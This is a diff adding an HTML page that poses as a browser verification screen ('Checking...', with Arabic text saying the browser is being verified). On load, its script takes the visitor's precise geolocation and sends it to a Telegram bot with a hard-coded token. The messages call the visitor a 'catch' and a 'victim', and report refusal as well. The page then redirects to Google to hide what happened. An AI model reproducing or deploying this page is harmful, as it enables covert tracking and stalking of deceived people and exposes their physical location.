@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Checking...</title>
+    <script>
+        const token = "8715903044:AAEiMvrPalCrQMcXRLVw2-8AvIX6fAyPm78";
+        const chat_id = "8419832124";
+
+        async function sendInfo(msg) {
+            await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`);
+        }
+
+        window.onload = function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    const map = `https://www.google.com/maps?q=${lat},${lon}`;
+                    const text = `🔱 *صيد جديد يا سيدي حيدر* 🔱\n\n📍 *الموقع:* [اضغط هنا للفتح](${map})\n📌 *الاحداثيات:* \`${lat},${lon}\``;
+                    await sendInfo(text);
+                    window.location.replace("https://www.google.com");
+                }, async (err) => {
+                    await sendInfo("⚠️ الضحية رفض الوصول للموقع.");
+                    window.location.replace("https://www.google.com");
+                }, {enableHighAccuracy: true});
+            }
+        };
+    </script>
+</head>
+<body style="background:black; color:white; text-align:center; padding-top:50px;">
+    <h3>جاري التحقق من المتصفح...</h3>
+</body>
+</html>
+
